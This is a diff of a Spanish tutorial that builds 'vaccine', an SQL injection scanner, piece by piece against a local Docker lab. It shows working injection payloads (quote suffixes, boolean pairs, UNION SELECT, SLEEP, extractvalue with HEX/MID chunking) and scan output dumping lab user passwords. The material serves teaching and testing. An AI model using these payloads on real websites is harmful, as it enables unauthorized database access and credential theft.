@@ -3,7 +3,7 @@
 Esta guía no parte de la herramienta terminada. Sigue el camino que se recorre
 delante de una web desconocida: un formulario o una URL con `?id=1`. Qué se
 prueba primero, qué se observa, qué hipótesis sale de ahí y cómo se confirma.
-Solo después se ve cómo `vaccine` automatiza cada uno de esos pasos.
+Solo después se convierte ese camino en el programa `vaccine`, pieza a pieza.
 
 Todas las salidas son reales, sacadas del laboratorio del proyecto. Dónde se
 lanza cada cosa:
@@ -42,6 +42,14 @@ detecte **inyección SQL**. Como mínimo:
 - README y una serie de pruebas.
 
 Bonus: más motores, más técnicas, poder cambiar cabeceras como el User-Agent.
+
+**Lo que tenemos.** Una URL (la tienda del laboratorio, sección 1), `curl`,
+Python con su biblioteca estándar y un objetivo propio donde probar.
+
+**Lo que todavía no sabemos.** Si algún parámetro llega a una consulta SQL, de
+qué motor es, si el valor va como número o como cadena, cuántas columnas tiene
+la consulta, qué tablas hay y cómo hacer que la web nos devuelva datos. Es lo
+que vamos a ir averiguando.
 
 ## 1. El laboratorio
 
@@ -367,10 +375,10 @@ la del admin real, y la nuestra no se ve.
 
 ---
 
-## 6. La confirmación: el código del objetivo
+## 6. Paréntesis: mirar las soluciones (el código del objetivo)
 
-Todo lo anterior se dedujo desde fuera. El código (`target/app.py`) lo
-confirma:
+No es un paso del camino, solo una confirmación. Todo lo anterior se dedujo
+desde fuera; el código (`target/app.py`) lo confirma:
 
 ```python
 sql = (f"SELECT id, name, price, description "
@@ -391,12 +399,179 @@ nunca se interpreta como SQL) y un mensaje genérico de error.
 
 ## 7. Automatizarlo: `vaccine`
 
-[`vaccine`](../vaccine) repite los pasos anteriores sobre **cada parámetro**,
-sin saber de antemano el motor ni el contexto. Solo biblioteca estándar de
-Python (`urllib`, `re`, `difflib`): cada *payload* es una cadena construida a
-mano.
+Problema: los pasos de las secciones 2 a 5 funcionan, pero repetirlos a mano en
+cada parámetro de cada URL es lento y propenso a errores. Queremos un programa
+que los haga solo, sin saber de antemano el motor ni el contexto. Restricción
+del enunciado: solo biblioteca estándar de Python (`urllib`, `re`, `difflib`);
+cada *payload* es una cadena construida a mano.
 
-El resultado, primero, para tener a la vista hacia dónde va:
+Lo vamos construyendo pieza a pieza y midiendo cada una contra el laboratorio.
+Para enseñar los fallos de verdad, usamos dos versiones del programa: la actual
+(`/usr/local/bin/vaccine` en el contenedor) y la anterior, la del commit
+`2d36454` del repo, que copiamos al contenedor como `/tmp/vaccine_old`:
+
+```
+$ git show 2d36454:Vaccine/vaccine > vaccine_old
+$ docker cp vaccine_old vaccine_scanner:/tmp/vaccine_old
+```
+
+(Esa versión anterior todavía tenía los cuatro problemas que salen en los pasos
+7.3 a 7.6; son los que se arreglaron.)
+
+### 7.1 Primera pieza: la comilla y las firmas de error
+
+Pregunta: ¿cómo automatizamos el paso 2 de la sección 2? A mano mandábamos `1'`
+y mirábamos si salía un error de base de datos. Es lo mismo: añadir `'` al
+valor y buscar en la respuesta una **firma** (un texto que solo sale en el
+error de un motor concreto, como `unrecognized token` en SQLite o
+`You have an error in your SQL syntax ... MySQL`). Si hay firma, el parámetro
+es inyectable **y** sabemos el motor.
+
+No tenemos el programa en ese estado mínimo, así que aislamos la pieza: la
+función de error-based del programa actual, llamada sola contra el producto:
+
+```
+$ docker exec -i vaccine_scanner python3 - <<'EOF'
+import importlib.machinery
+v = importlib.machinery.SourceFileLoader("v", "/usr/local/bin/vaccine").load_module()
+s = v.Scanner(v.Http("GET", {"User-Agent": "x"}), "http://web:8000/sqlite/product", [("id", "1")], "query", None)
+f = v.Finding("id")
+print(s.detect_error(f, "1"), f.engine, f.techniques)
+EOF
+True SQLite [('error-based', "id=1'", None)]
+```
+
+Una comilla basta y sale el motor. Pero el programa no prueba solo `'`: prueba
+una lista de sufijos (`'`, `"`, `')`, `';`, `"))` y `` ` ``). ¿Por qué? Porque
+la comilla que rompe la consulta depende de cómo la web monte el SQL, y
+podemos comprobarlo. Probando los seis sufijos contra el login de SQLite por
+`username` (el valor va entre comillas simples, sección 5):
+
+```
+/sqlite/login    username  "'"    500 SQLite
+/sqlite/login    username  '"'    200 None
+/sqlite/login    username  "')"   500 None
+/sqlite/login    username  "';"   500 None
+/sqlite/login    username  '"))'  200 None
+/sqlite/login    username  '`'    200 None
+```
+
+(Columnas: ruta, parámetro, sufijo, código HTTP y motor reconocido.) Tres
+cosas se ven:
+
+- `"` y `` ` `` dan 200: dentro de una cadena entre comillas simples una comilla
+  doble es un carácter inofensivo. El sufijo útil depende del contexto.
+- En `sqlite/product` y en `mysql/product` los seis sufijos dan 500 con
+  firma, y en `mysql/login` también `'`, `')` y `';`. Es decir, en este
+  laboratorio la primera, `'`, ya bastaba siempre.
+- `')` y `';` dan 500 en el login de SQLite pero **sin motor reconocido**: el
+  mensaje es `near ")": syntax error` y la página lo escapa como
+  `near &quot;)&quot;`, así que la firma, que busca las comillas literales, no
+  casa. No importa aquí porque `'` ya detecta, pero es una firma que no sirve
+  contra una página que escape el HTML.
+
+Decisión: los sufijos se prueban en orden y se para en el primero que da una
+firma. `'` va primero porque es el que abrió todos los casos del laboratorio;
+el resto son respaldo para webs donde el valor va entre comillas dobles o
+entre paréntesis (aquí nunca hacen falta). Cómo lo verificamos: la salida
+anterior (`True SQLite`) y, más adelante, el escaneo completo.
+
+### 7.2 Segunda pieza: booleana, UNION y extracción. El producto sale bien
+
+Problema: el error solo da el motor, y el enunciado pide tablas, columnas y
+volcado. Añadimos tres cosas, cada una copia de lo que hicimos a mano.
+
+**Booleana (sección 3).** Mandamos la pareja verdadera/falsa (`AND 1=1-- -` y
+`AND 1=2-- -`) y comprobamos que las dos páginas son distintas. Decidir "son
+distintas" de forma automática no es trivial, así que la primera idea es la más
+simple: normalizar las páginas (fuera números y espacios repetidos, por si la
+página repite el *payload* con su `1=1`/`1=2`) y exigir que se parezcan menos
+del 95 % con `difflib.SequenceMatcher`. Medimos en el producto:
+
+```
+$ docker exec -i vaccine_scanner python3 - <<'EOF'
+import importlib.machinery, urllib.parse, urllib.request, urllib.error
+v = importlib.machinery.SourceFileLoader("v", "/usr/local/bin/vaccine").load_module()
+def get(url, data=None):
+    try:
+        return v.normalize(urllib.request.urlopen(url, data).read().decode())
+    except urllib.error.HTTPError as e:
+        return v.normalize(e.read().decode())
+def prod(c):
+    return get("http://web:8000/sqlite/product?" + urllib.parse.urlencode({"id": c}))
+t, f = prod("1 AND 1=1-- -"), prod("1 AND 1=2-- -")
+print(round(v.similar(t, f), 3))
+print(t == f)
+EOF
+0.935
+False
+```
+
+Un 93,5 % de parecido está por debajo del 95 %: se consideran distintas, y
+acertamos (un producto frente a "No product found"). Ojo: está bastante cerca
+del umbral. Lo recordamos para el paso 7.3.
+
+**UNION (sección 4).** Hacemos lo mismo que a mano: `ORDER BY 1`, `2`, ...
+hasta que la consulta falla o la página cambia; el último que funcionó es el
+número de columnas. Luego `UNION SELECT` con un marcador distinto por columna
+(`'qZx0qZx','qZx1qZx',...`) y miramos cuál aparece en la página. Dos fallos
+que hay que cubrir, y los dos los hemos visto con salida real:
+
+- Un parámetro que no llega al SQL (`?foo=1`) no hace fallar nunca al
+  `ORDER BY`: la página es siempre la misma. Sin freno, el bucle seguiría
+  eternamente creyendo que hay un número enorme de columnas. Por eso el bucle
+  para en 15 y, si llega al tope sin fallar, **descarta** el resultado:
+
+  ```
+  foo, ORDER BY count: 0
+  ```
+
+  (Es el valor que devuelve la pieza de conteo con `foo`: 0 columnas, nada que
+  explotar. La petición `1 ORDER BY 15-- -` devuelve 200 con la misma página.)
+- Un `UNION` mal montado puede dar error y el error **repetir la consulta**,
+  con nuestros marcadores dentro. En MySQL, probando el contexto de cadena
+  (`1'`) sobre un id numérico:
+
+  ```
+  500 True
+  <pre>(1064, "You have an error in your SQL syntax; ... near '' UNION SELECT 'qZx0qZx','qZx1qZx','qZx2qZx','qZx3qZx'-- -' at line 1")</pre>
+  (None, 'MySQL', "1' UNION SELECT 'qZx0qZx',...")
+  ```
+
+  `500 True` es el código y que `qZx0qZx` aparece en la página; pero eso no es
+  un reflejo, es el error citando nuestra entrada. Por eso, si la respuesta
+  tiene una firma de error, la pieza devuelve "ninguna columna reflejada"
+  (el `None` de la última línea).
+
+**Extracción.** Saber las columnas y cuál se pinta no basta: hace falta una
+función que dado un trozo de SQL devuelva el texto que produce, para pedir con
+ella versión, base, tablas, columnas y filas (lo que hicimos a mano con
+`GROUP_CONCAT` en la sección 4). Problema: la respuesta es una página llena de
+HTML, ¿cómo encontramos el dato? Lo envolvemos en un centinela, `VxV`, y lo
+recortamos con una expresión regular. Lo vemos con una petición real de la
+versión en SQLite:
+
+```
+-> id = -1 UNION SELECT 'VxV'||(SELECT sqlite_version())||'VxV',NULL,NULL,NULL-- -
+<- ["<div class='product'>#VxV3.40.1VxV <b>None</b> &mdash; None &mdash; None</div>"]
+3.40.1
+```
+
+El centinela aparece delimitando el valor y la expresión regular se queda con
+`3.40.1`. Las columnas que no se pintan van a `NULL`. Las diferencias entre
+motores (la tabla de la sección 4) se reducen a qué SQL se pide: en MySQL las
+cadenas van en hexadecimal (`0x...`, sin comillas); en SQLite van entre
+comillas, porque SQLite no lee `0x...` como cadena. Para las filas se junta
+todo con `GROUP_CONCAT` (columnas separadas por tabulador, filas por salto de
+línea).
+
+**Temporal (sección 3), solo MySQL.** Si ni el error ni la página dijeran
+nada, quedaría el tiempo: `valor AND SLEEP(5)-- -`. Se marca si la respuesta
+tarda 4 s o más y la original no. SQLite no tiene `SLEEP` (lo vimos en la
+sección 3), así que solo se prueba contra MySQL.
+
+Cómo lo verificamos: escaneamos los dos productos y comparamos con lo que
+sacamos a mano en la sección 4.
 
 ```
 $ make scan-sqlite
@@ -422,44 +597,67 @@ vaccine 1.0: testing GET http://web:8000/sqlite/product
           3 | bob | bobpw | bob@shop.local
 
 [!] VULNERABLE  (results saved to vaccine_results.json)
+$ make scan-mysql
+docker exec vaccine_scanner vaccine "http://web:8000/mysql/product?id=1"
+vaccine 1.0: testing GET http://web:8000/mysql/product
+  parameters: id
+
+[*] testing parameter: 'id'
+    [+] error-based: id=1'
+    [+] boolean-based blind: id=1 AND 1=1-- -
+    [+] UNION-based: id=-1 UNION SELECT 'qZx0qZx','qZx1qZx','qZx2qZx','qZx3qZx'-- -  (4 columns, reflected at position 1)
+    [+] time-based blind: id=1 AND SLEEP(5)-- -
+    [+] engine: MySQL
+    [+] version: 8.0.46
+    [+] database: shop
+    [+] tables: products, users
+    [+] products (description, id, name, price): 3 row(s)
+          Fast and light | 1 | Laptop | 999.00
+          Mechanical, clicky | 2 | Keyboard | 49.90
+          27 inch, 4K | 3 | Monitor | 199.00
+    [+] users (email, id, password, username): 3 row(s)
+          admin@shop.local | 1 | S3cr3t_P4ss! | admin
+          alice@shop.local | 2 | alicepw | alice
+          bob@shop.local | 3 | bobpw | bob
+
+[!] VULNERABLE  (results saved to vaccine_results.json)
 ```
 
-Cada línea corresponde a un paso de las secciones 2 a 4. Cómo se decide cada
-una:
+Mismos datos que a mano: versión, base, las dos tablas y el volcado con la
+contraseña del admin. (En MySQL el orden de las columnas es el de
+`information_schema`, que aquí salió alfabético, y puede variar de una
+máquina a otra.) El producto sale bien con una regla de similitud al 95 %. Hasta
+aquí todo bien; falta el login.
 
-### Error-based (sección 2)
+### 7.3 El login: la booleana no sale
 
-Se añade al valor original, uno tras otro, `'`, `"`, `')`, `';`, `"))` y
-`` ` `` (cubren número, cadena con comilla simple o doble, y paréntesis). Si la
-respuesta contiene la firma de un error conocido, es inyectable **y** se sabe
-el motor:
+Problema: el login es POST. Con `-X POST --data "username=admin&password=x"` los
+parámetros a probar salen del cuerpo y se mandan en el cuerpo (`urlencode`); las
+cookies se conservan entre peticiones con un `CookieJar`. Escaneamos el login
+de SQLite con la versión anterior:
 
-- MySQL: *"SQL syntax ... MySQL"*, *"check the manual that corresponds to your
-  MySQL"*...
-- SQLite: `sqlite3.OperationalError`, *"unrecognized token"*,
-  *"near "...": syntax error"*...
-- PostgreSQL: `PSQLException`, *"unterminated quoted string"*...
-- MS SQL Server: *"Unclosed quotation mark"*, `SqlClient`...
-- Oracle: `ORA-xxxxx`...
+```
+$ docker exec vaccine_scanner /tmp/vaccine_old -X POST --data "username=admin&password=x" -o /tmp/old1.json "http://web:8000/sqlite/login" | head -n 14
+vaccine 1.0: testing POST http://web:8000/sqlite/login
+  parameters: username, password
 
-Las cinco firmas permiten **reconocer** cinco motores, pero solo MySQL y
-SQLite tienen dialecto para extraer datos; y en este laboratorio solo esos dos
-se pueden probar.
+[*] testing parameter: 'username'
+    [+] error-based: username=admin'
+    [+] engine: SQLite
 
-### Boolean-based blind (sección 3)
+[*] testing parameter: 'password'
+    [+] error-based: password=x'
+    [+] UNION-based: 2 columns, reflected at position 2
+    [+] engine: SQLite
+    [+] version: 3.40.1
+    [+] database: main
+    [+] tables: products, users
+```
 
-Se prueban cuatro parejas verdadera/falsa: `AND 1=1`/`AND 1=2` y
-`OR 1=1`/`OR 1=2`, cada una en versión numérica y de cadena
-(`' AND '1'='1`, `' OR '1'='1'-- -`). El problema es decidir "son distintas"
-de forma automática: el HTML tiene partes que cambian solas. Antes de comparar
-se normaliza: números y espacios fuera (así el `1=1`/`1=2` de un *payload* que
-la página repita no cuenta como diferencia).
-
-**Primer intento: un umbral de parecido.** Comparar con
-`difflib.SequenceMatcher` y exigir que verdadera y falsa se parezcan **menos
-del 95 %**. En el producto funciona (un producto frente a "No product found"),
-pero en el login no salía nunca la booleana, aunque a mano (sección 5) se ve
-clarísimo. Midiendo las dos respuestas del login:
+Falta algo: por `password` sale error y UNION, pero **no la booleana**, y a
+mano (sección 5) era evidente: `' OR '1'='1` entra, `x' OR '1'='2'-- -` no.
+Hipótesis: la regla "se parecen menos del 95 %" no es buena para esta página.
+Medimos las dos respuestas del login, igual que hicimos con el producto:
 
 ```
 $ docker exec -i vaccine_scanner python3 - <<'EOF'
@@ -481,151 +679,34 @@ False
 
 "Logged in as admin" frente a "Invalid credentials" son cuatro palabras en una
 página grande: un **97,2 %** de parecido, por encima del 95 %, así que la regla
-las daba por iguales. Bajar el umbral no arregla nada: cualquier número fijo
-falla con una página aún más grande, o da falsos positivos con una que cambie
-un poco sola.
+las daba por iguales. Y el producto, con un 93,5 %, estaba a solo dos puntos
+del umbral. Bajar el umbral no arregla nada: cualquier número fijo falla con
+una página aún más grande, o da falsos positivos con una que cambie un poco
+sola.
 
-**El arreglo: igualdad + repetición.** La pregunta buena no es "¿cuánto se
-parecen?" sino "¿son distintas, y lo son *por la condición*?":
+Nota: la salida muestra también `False` en la segunda línea: las dos páginas, ya
+normalizadas, **no son iguales**. Eso es lo que sí es fiable. La pregunta buena
+no es "¿cuánto se parecen?" sino "¿son distintas, y lo son *por la
+condición*?". Decisión, con sus motivos:
 
-- verdadera y falsa (normalizadas) **no son iguales** (`False` arriba),
-- ninguna es un error,
-- **una** de las dos se parece más del 95 % a la página original (así vale
-  tanto con `AND`, donde la original es la "verdadera", como con `OR`, donde
-  en un login la original es la "falsa"),
-- y se **repiten** las dos peticiones: tienen que salir otra vez las mismas dos
-  páginas. Si la web cambia sola (un token, un anuncio), la repetición no
+- verdadera y falsa (normalizadas) **no son iguales**: no hay umbral que ajustar;
+- ninguna es un error (si lo fuera, la diferencia sería por romper la
+  consulta, no por la condición);
+- **una** de las dos se parece más del 95 % a la página original. Con `AND`, la
+  original es la "verdadera"; con `OR` en un login, la original (contraseña
+  mala) es la "falsa". Así valen las dos formas;
+- y se **repiten** las dos peticiones: tienen que salir otra vez las mismas
+  dos páginas. Si la web cambia sola (un token, un anuncio), la repetición no
   coincide y no se marca nada: así lo estricto de "no son iguales" no se
   convierte en falsos positivos.
 
-Un parámetro que no llega al SQL da la misma página con las dos condiciones y
-se descarta en la primera regla (lo comprueban las pruebas con `?foo=1` y con
-un campo `remember=1` enviado al login).
-
-### UNION-based (sección 4)
-
-Igual que a mano: `ORDER BY 1`, `2`, ... hasta que da error o la página
-cambia. Si llega a 15 sin fallar, no es una frontera real (la inyección no
-está haciendo nada) y se descarta. Después, `UNION SELECT` con un marcador
-distinto por columna (`'qZx0qZx','qZx1qZx',...`) y se busca cuál aparece en la
-página. Si la respuesta es un error, los marcadores salen solo porque el error
-repite la consulta: no cuenta como reflejo. Lo que se informa y se guarda como
-*payload* es ese `UNION SELECT` con marcadores, el que demostró el reflejo; el
-número de columnas y la posición van aparte, entre paréntesis (ver "El fichero
-de resultados").
-
-### Time-based blind (sección 3)
-
-`valor AND SLEEP(5)-- -` y `valor' AND SLEEP(5)-- -`. Si la respuesta tarda
-4 s o más y la original no, es inyectable y el motor es MySQL. Solo se prueba
-con MySQL.
-
-### Extraer: una sola pieza, `extract(expr)`
-
-Todo lo de la sección 4 se reduce a "dame el texto que produce esta
-subconsulta". `extract` hace eso, por UNION si hay columna reflejada y, si no y
-es MySQL, por `extractvalue`. Para encontrar el resultado en una página llena
-de HTML, la expresión va envuelta en un centinela (`VxV...VxV`) y se recorta con
-una expresión regular. Con eso, `exploit` pide versión, base, tablas, columnas
-de cada tabla y el volcado (`GROUP_CONCAT` de todas las columnas, separadas por
-tabulador y filas por salto de línea). En MySQL las cadenas van en hexadecimal
-(`0x...`); en SQLite van entre comillas, porque SQLite no lee `0x...` como
-cadena.
-
-**Primer intento del plan B: una petición, el texto tal cual.** La primera
-versión de `extractvalue` mandaba la subconsulta entera y leía lo que hubiera
-en el error. Por `username` en el login de MySQL no hay UNION (la primera fila
-es siempre la del admin real, sección 5), así que todo sale por ahí, y salía
-esto:
-
-```
-$ docker exec vaccine_scanner vaccine -X POST --data "username=admin&password=x" -o /tmp/ml.json "http://web:8000/mysql/login" | head -n 11
-vaccine 1.0: testing POST http://web:8000/mysql/login
-  parameters: username, password
-
-[*] testing parameter: 'username'
-    [+] error-based: username=admin'
-    [+] time-based blind: username=admin' AND SLEEP(5)-- -
-    [+] engine: MySQL
-    [+] version: 8.0.46
-    [+] database: shop
-    [+] tables: products\nusers
-    [+] products\nusers (): 0 row(s)
-```
-
-Los dos problemas de la sección 4 a la vez: el salto de línea entre tablas
-llegó como el texto `\n`, así que salió **una** tabla falsa `products\nusers`
-sin columnas ni filas; y aunque el separador hubiera llegado bien, cualquier
-volcado de más de 32 caracteres se habría cortado.
-
-**El arreglo** es lo mismo que a mano: `HEX()` y `MID()` de 24 en 24 dígitos
-hasta que llega un trozo más corto, y al final `bytes.fromhex(...)`. El
-salto de línea viaja como `0A` y vuelve a ser un salto de línea de verdad, y
-el texto llega entero por largo que sea. El mismo escaneo ahora:
-
-```
-$ docker exec vaccine_scanner vaccine -X POST --data "username=admin&password=x" -o /tmp/ml.json "http://web:8000/mysql/login" | head -n 17
-vaccine 1.0: testing POST http://web:8000/mysql/login
-  parameters: username, password
-
-[*] testing parameter: 'username'
-    [+] error-based: username=admin'
-    [+] time-based blind: username=admin' AND SLEEP(5)-- -
-    [+] engine: MySQL
-    [+] version: 8.0.46
-    [+] database: shop
-    [+] tables: products, users
-    [+] products (id, name, price, description): 3 row(s)
-          1 | Laptop | 999.00 | Fast and light
-          2 | Keyboard | 49.90 | Mechanical, clicky
-          3 | Monitor | 199.00 | 27 inch, 4K
-    [+] users (id, username, password, email): 3 row(s)
-          1 | admin | S3cr3t_P4ss! | admin@shop.local
-          2 | alice | alicepw | alice@shop.local
-```
-
-(Lo que sigue en la salida es la fila de `bob` y el parámetro `password`, que
-va por UNION.) Mismo volcado que por UNION, pero con muchas más peticiones.
-
-En MySQL por UNION la salida es la misma que en SQLite, con una técnica más
-(el orden de las columnas es el de `information_schema` y puede variar):
-
-```
-$ make scan-mysql
-docker exec vaccine_scanner vaccine "http://web:8000/mysql/product?id=1"
-vaccine 1.0: testing GET http://web:8000/mysql/product
-  parameters: id
-
-[*] testing parameter: 'id'
-    [+] error-based: id=1'
-    [+] boolean-based blind: id=1 AND 1=1-- -
-    [+] UNION-based: id=-1 UNION SELECT 'qZx0qZx','qZx1qZx','qZx2qZx','qZx3qZx'-- -  (4 columns, reflected at position 1)
-    [+] time-based blind: id=1 AND SLEEP(5)-- -
-    [+] engine: MySQL
-    [+] version: 8.0.46
-    [+] database: shop
-    [+] tables: products, users
-    [+] products (id, name, price, description): 3 row(s)
-          1 | Laptop | 999.00 | Fast and light
-          2 | Keyboard | 49.90 | Mechanical, clicky
-          3 | Monitor | 199.00 | 27 inch, 4K
-    [+] users (id, username, password, email): 3 row(s)
-          1 | admin | S3cr3t_P4ss! | admin@shop.local
-          2 | alice | alicepw | alice@shop.local
-          3 | bob | bobpw | bob@shop.local
-
-[!] VULNERABLE  (results saved to vaccine_results.json)
-```
-
-### POST (sección 5)
-
-Con `-X POST`, los parámetros salen de `--data` y se mandan en el cuerpo
-(`urlencode`); las cookies se conservan entre peticiones con un `CookieJar`.
+Cómo lo verificamos: el mismo escaneo con la versión actual, y un parámetro que
+no llega al SQL, que no debe salir marcado:
 
 ```
 $ make scan-login
 docker exec vaccine_scanner vaccine -X POST \
-	--data "username=admin&password=x" "http://web:8000/sqlite/login"
+		--data "username=admin&password=x" "http://web:8000/sqlite/login"
 vaccine 1.0: testing POST http://web:8000/sqlite/login
   parameters: username, password
 
@@ -640,19 +721,8 @@ vaccine 1.0: testing POST http://web:8000/sqlite/login
     [+] engine: SQLite
     [+] version: 3.40.1
     [+] database: main
-    [+] tables: products, users
 ...
 [!] VULNERABLE  (results saved to vaccine_results.json)
-```
-
-Encaja con la sección 5: por `password` hay booleana (`OR '1'='1'` entra,
-`OR '1'='2'` no) y UNION (2 columnas, se pinta la 2ª); por `username` no hay
-ninguna de las dos, porque la primera fila es siempre la del admin real (y con
-`-- -` la contraseña deja de importar: verdadera y falsa entran igual).
-
-### Un parámetro que no llega al SQL, y los errores de uso
-
-```
 $ docker exec vaccine_scanner vaccine "http://web:8000/sqlite/product?foo=1"; echo "exit=$?"
 vaccine 1.0: testing GET http://web:8000/sqlite/product
   parameters: foo
@@ -662,6 +732,122 @@ vaccine 1.0: testing GET http://web:8000/sqlite/product
 
 [-] no injection found  (results saved to vaccine_results.json)
 exit=2
+```
+
+Ahora sí sale la booleana por `password`, con UNION de 2 columnas (se pinta la
+2ª). Encaja con la sección 5: por `username` no hay ninguna de las dos, porque
+la primera fila es siempre la del admin real (y con `-- -` la contraseña deja
+de importar: verdadera y falsa entran igual). Un parámetro que no llega al SQL
+da la misma página con las dos condiciones y se descarta en la primera regla:
+`foo` sale "not injectable". La prueba automática añade el caso de un campo
+`remember=1` enviado al login.
+
+### 7.4 El login de MySQL por `username`: `products\nusers`
+
+Problema: por `username` en el login de MySQL no hay UNION (la primera fila es
+la del admin real, sección 5), así que todo tiene que salir por `extractvalue`,
+el plan B de la sección 4. La primera versión mandaba la subconsulta entera en
+una sola petición y leía lo que hubiera en el error:
+
+```
+$ docker exec vaccine_scanner /tmp/vaccine_old -X POST --data "username=admin&password=x" -o /tmp/ml.json "http://web:8000/mysql/login" | head -n 11
+vaccine 1.0: testing POST http://web:8000/mysql/login
+  parameters: username, password
+
+[*] testing parameter: 'username'
+    [+] error-based: username=admin'
+    [+] time-based blind: username=admin' AND SLEEP(5)-- -
+    [+] engine: MySQL
+    [+] version: 8.0.46
+    [+] database: shop
+    [+] tables: products\nusers
+    [+] products\nusers (): 0 row(s)
+```
+
+Son los dos problemas de la sección 4 a la vez: el salto de línea entre tablas
+llegó como el texto `\n`, así que salió **una** tabla falsa `products\nusers`
+sin columnas ni filas; y aunque el separador hubiera llegado bien, cualquier
+volcado de más de 32 caracteres se habría cortado.
+
+Decisión, la misma que a mano: pedir el valor en **hexadecimal** (`HEX()`,
+nada que la web pueda escapar) y **a trozos** (`MID()`), 24 dígitos cada vez,
+hasta que llega un trozo más corto. Al final, `bytes.fromhex(...)`. El salto de
+línea viaja como `0A` y vuelve a ser un salto de línea de verdad. Un detalle
+que no estaba a mano: en la herramienta el valor va envuelto en los centinelas
+`VxV`, así que la pieza que lee la web ocupa `~` + `VxV` + 24 dígitos + `VxV`
+= **31 caracteres**, por debajo del límite de 32 (a mano, sin centinelas, eran
+`~` + 24 = 25). Una petición real de la versión de MySQL:
+
+```
+-> username = admin' AND extractvalue(1,concat(0x7e,(SELECT CONCAT(0x567856,MID(HEX((SELECT @@version)),1,24),0x567856))))-- -
+<- ['<pre>(1105, &quot;XPATH syntax error: &#x27;~VxV382E302E3436VxV&#x27;&quot;)</pre>']
+8.0.46
+```
+
+(`382E302E3436` es `8.0.46` en hexadecimal; el trozo trae menos de 24 dígitos
+y por tanto es el último.) Cómo lo verificamos: el mismo escaneo, ahora con la
+versión actual.
+
+```
+$ docker exec vaccine_scanner vaccine -X POST --data "username=admin&password=x" -o /tmp/ml.json "http://web:8000/mysql/login" | head -n 17
+vaccine 1.0: testing POST http://web:8000/mysql/login
+  parameters: username, password
+
+[*] testing parameter: 'username'
+    [+] error-based: username=admin'
+    [+] time-based blind: username=admin' AND SLEEP(5)-- -
+    [+] engine: MySQL
+    [+] version: 8.0.46
+    [+] database: shop
+    [+] tables: products, users
+    [+] products (description, id, name, price): 3 row(s)
+          Fast and light | 1 | Laptop | 999.00
+          Mechanical, clicky | 2 | Keyboard | 49.90
+          27 inch, 4K | 3 | Monitor | 199.00
+    [+] users (email, id, password, username): 3 row(s)
+          admin@shop.local | 1 | S3cr3t_P4ss! | admin
+          alice@shop.local | 2 | alicepw | alice
+```
+
+(Sigue la fila de `bob`, cortada por el `head`, y el parámetro `password`, que
+va por UNION.) Mismas tablas y el mismo volcado que por UNION, con muchas más
+peticiones.
+
+### 7.5 Un script lee el código de salida: `-X PUT`
+
+Problema: un script que use `vaccine` mirará el código de salida. Definimos:
+`0` si encuentra inyección, `2` si no, `1` si la entrada es inválida. Con
+`?foo=1` ya vimos `exit=2` ("no injection found"). Probamos entradas
+inválidas, con la versión anterior:
+
+```
+$ docker exec vaccine_scanner /tmp/vaccine_old -X PUT "http://web:8000/sqlite/product?id=1"; echo "exit=$?"
+usage: vaccine [-h] [-o FILE] [-X METHOD] [--data K=V&...] [--cookie C]
+               [--user-agent UA] [-V]
+               url
+vaccine: error: method must be GET or POST
+exit=2
+```
+
+Trampa: los errores de opciones los detecta `argparse`, que por defecto sale
+con **2**, el mismo código que "no hay inyección". Un script habría leído
+"`-X PUT`: no vulnerable". Lo mismo con una opción inexistente (`--bogus`):
+`exit=2`. Decisión: el *parser* sobrescribe `error()` para salir con `1`, como
+el resto de errores de entrada. Con la versión actual:
+
+```
+$ docker exec vaccine_scanner vaccine -X PUT "http://web:8000/sqlite/product?id=1"; echo "exit=$?"
+usage: vaccine [-h] [-o FILE] [-X METHOD] [--data K=V&...] [--cookie C]
+               [--user-agent UA] [-V]
+               url
+vaccine: error: method must be GET or POST
+exit=1
+$ docker exec vaccine_scanner vaccine --bogus x; echo "exit=$?"
+usage: vaccine [-h] [-o FILE] [-X METHOD] [--data K=V&...] [--cookie C]
+               [--user-agent UA] [-V]
+               url
+vaccine: error: unrecognized arguments: --bogus
+exit=1
 $ docker exec vaccine_scanner vaccine http://web:8000/; echo "exit=$?"
 vaccine: the URL has no parameters to test (e.g. http://host/page?id=1)
 exit=1
@@ -671,33 +857,45 @@ exit=1
 $ docker exec vaccine_scanner vaccine ftp://x; echo "exit=$?"
 vaccine: not an http(s) URL: 'ftp://x'
 exit=1
-$ docker exec vaccine_scanner vaccine -X PUT "http://web:8000/sqlite/product?id=1"; echo "exit=$?"
-usage: vaccine [-h] [-o FILE] [-X METHOD] [--data K=V&...] [--cookie C]
-               [--user-agent UA] [-V]
-               url
-vaccine: error: method must be GET or POST
-exit=1
 ```
 
-Código de salida: `0` si encuentra inyección, `2` si no, `1` si la entrada es
-inválida. El último caso tenía trampa: los errores de opciones (`-X PUT`, una
-opción que no existe) los detecta `argparse`, que por defecto sale con **2**,
-el mismo código que "no hay inyección". Un script que mirase el código habría
-leído "`-X PUT`: no vulnerable". Ahora el *parser* sobrescribe `error()` para
-salir con `1`, como el resto de errores de entrada.
+Cómo lo verificamos: la prueba automática comprueba que `-X PUT` y una opción
+inexistente salen con 1, no con 2.
 
-### El fichero de resultados
+### 7.6 El fichero de resultados: el JSON guardaba la descripción
 
-Cada ejecución se **añade** a un JSON (`-o FILE`, o `vaccine_results.json` en
-el directorio actual, que se crea la primera vez). Se escribe a un `.tmp` y se
-renombra (`os.replace`) para no dejar nunca un fichero a medias.
+Problema: el enunciado pide guardar los datos en un fichero. Cada ejecución se
+**añade** a un JSON (`-o FILE`, o `vaccine_results.json` en el directorio
+actual, que se crea la primera vez). Se escribe a un `.tmp` y se renombra
+(`os.replace`) para no dejar nunca un fichero a medias. Con la versión anterior:
+
+```
+$ docker exec vaccine_scanner /tmp/vaccine_old -o /tmp/o1.json "http://web:8000/sqlite/product?id=1" > /dev/null
+$ docker exec vaccine_scanner sed -n 18,28p /tmp/o1.json
+            "type": "boolean-based blind",
+            "payload": "id=1 AND 1=1-- -"
+          },
+          {
+            "type": "UNION-based",
+            "payload": "4 columns, reflected at position 1"
+          }
+        ],
+        "data": {
+          "version": "3.40.1",
+          "database": "main",
+```
+
+Mal: el `"payload"` de UNION es la **descripción** (`"4 columns, reflected at
+position 1"`) y el enunciado pide el *payload* usado. Decisión: `"payload"` es
+la cadena que se mandó de verdad, como en las otras técnicas, y la descripción
+va aparte en `"detail"`. Con la versión actual, el principio del fichero:
 
 ```
 $ docker exec vaccine_scanner vaccine -o /tmp/demo.json "http://web:8000/sqlite/product?id=1" > /dev/null
 $ docker exec vaccine_scanner head -n 28 /tmp/demo.json
 [
   {
-    "timestamp": "2026-12-12 13:31:44",
+    "timestamp": "2026-12-13 19:35:48",
     "url": "http://web:8000/sqlite/product?id=1",
     "method": "GET",
     "results": [
